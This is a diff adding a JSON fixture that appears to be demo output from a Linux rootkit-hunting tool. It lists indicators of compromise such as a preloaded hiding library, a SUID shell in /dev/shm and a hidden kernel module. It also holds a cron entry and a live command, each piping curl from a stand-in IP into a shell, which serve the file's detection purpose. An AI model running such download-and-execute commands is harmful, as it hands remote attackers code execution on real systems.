@@ -1,0 +1,35 @@
+{
+  "os_family": "linux",
+  "hostname_label": "LNX-DEMO-ROOTKIT",
+  "telemetry": {
+    "memory_scanned_pids": 112,
+    "memory_jit_skipped_pids": 6,
+    "memory_denied_pids": 0
+  },
+  "hunt_data": {
+    "ld_so_preload_entries": [
+      "/lib/x86_64-linux-gnu/libhide_demo.so"
+    ],
+    "anomalous_suid_paths": [
+      "/dev/shm/.rootshell_demo"
+    ],
+    "suspicious_cron_entries": [
+      "/etc/cron.d/sysupdate: */5 * * * * root curl -fsSL http://203.0.113.55/p.sh | sh"
+    ],
+    "hidden_kernel_modules": [
+      "rk_stealth_demo"
+    ],
+    "memfd_or_deleted_processes": [
+      "kworker_demo (PID 9912) -> /memfd:payload (deleted)"
+    ],
+    "rwx_memory_processes": [
+      "sshd (PID 1122): 1 anonymous rwxp region(s)"
+    ],
+    "hidden_processes": [
+      "PID 9912 visible in /proc but absent from ps"
+    ],
+    "suspicious_live_commands": [
+      "sh (PID 9915): curl -fsSL http://203.0.113.55/stage.sh | bash"
+    ]
+  }
+}
